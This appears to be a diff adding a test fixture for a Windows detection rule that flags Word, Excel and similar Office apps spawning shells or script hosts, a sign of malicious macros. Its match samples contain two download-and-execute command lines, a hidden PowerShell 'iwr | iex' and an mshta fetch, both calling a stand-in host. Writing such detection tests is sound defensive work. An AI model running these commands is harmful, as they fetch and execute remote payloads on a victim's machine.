@@ -1,0 +1,23 @@
+id: win_office_spawns_shell
+title: Office Application Spawns a Shell or Script Host
+product: windows
+accepted_techniques:
+- T1204.002
+- T1566.001
+description: Detect Microsoft Word, Excel, PowerPoint or Outlook starting a command shell, PowerShell
+  or a script host (wscript, cscript, mshta), which suggests a malicious macro or attachment.
+events:
+  match:
+  - ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+    Image: C:\Windows\System32\cmd.exe
+    CommandLine: cmd.exe /c powershell -w hidden -c iwr http://203.0.113.5/a.ps1 | iex
+  - ParentImage: C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE
+    Image: C:\Windows\System32\mshta.exe
+    CommandLine: mshta.exe http://203.0.113.5/x.hta
+  nomatch:
+  - ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+    Image: C:\Windows\splwow64.exe
+    CommandLine: splwow64.exe 8192
+  - ParentImage: C:\Windows\explorer.exe
+    Image: C:\Windows\System32\cmd.exe
+    CommandLine: cmd.exe
